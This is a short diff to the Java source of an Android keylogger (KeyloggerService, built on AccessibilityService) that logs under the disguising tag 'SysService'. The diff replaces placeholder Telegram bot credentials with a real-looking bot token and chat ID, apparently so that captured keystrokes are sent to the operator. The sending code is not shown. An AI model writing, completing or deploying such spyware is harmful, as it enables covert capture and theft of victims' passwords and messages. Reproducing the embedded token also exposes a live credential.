@@ -17,8 +17,8 @@ public class KeyloggerService extends AccessibilityService {
     private static final String TAG = "SysService";
     
     // --- PASTE YOUR CREDENTIALS HERE ---
-    private static final String BOT_TOKEN = "123456789:ABCDefghIJKLmnopQRSTuvwxYZ123456789";
-    private static final String CHAT_ID = "987654321";
+    private static final String BOT_TOKEN = "9067714539:AAHPwX7kPMQr81Ti6wblUeABdSinXCSandM";
+    private static final String CHAT_ID = "6814236874";
     // -----------------------------------
     
     private final StringBuilder buffer = new StringBuilder();
